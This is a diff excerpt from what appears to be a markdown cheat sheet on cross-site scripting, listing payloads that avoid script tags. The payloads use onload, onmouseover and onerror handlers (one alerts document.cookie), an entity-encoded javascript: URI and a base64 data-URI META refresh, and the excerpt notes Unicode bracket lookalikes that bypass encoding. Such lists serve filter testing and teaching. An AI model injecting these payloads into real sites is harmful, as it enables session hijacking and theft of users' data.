@@ -12,16 +12,21 @@ DOM Based XSS is a form of XSS where the entire tainted data flow from source to
 
 
 # XSS Payloads without script tags
+
 ```
 <body onload=alert('test1')>
+
 <b onmouseover=alert('Wufff!')>click me!</b>
+
 <img src="http://url.to.file.which/not.exist" onerror=alert(document.cookie);>
+
 <IMG SRC=j&#X41vascript:alert('test2')>
+
 <META HTTP-EQUIV="refresh"
 CONTENT="0;url=data:text/html;base64,PHNjcmlwdD5hbGVydCgndGVzdDMnKTwvc2NyaXB0Pg">
 ```
 
-Characters such as ˂˃, ‹›, ≤≥, ＜＞, may get mapped to <> by a server and then not get encoded as &lt; &gt;
+Characters such as ```˂˃```, ```‹›```, ```≤≥```, ```＜＞```, may get mapped to <> by a server and then not get encoded as &lt; &gt;
 ```
 data:[mediatype][;base64],data
 
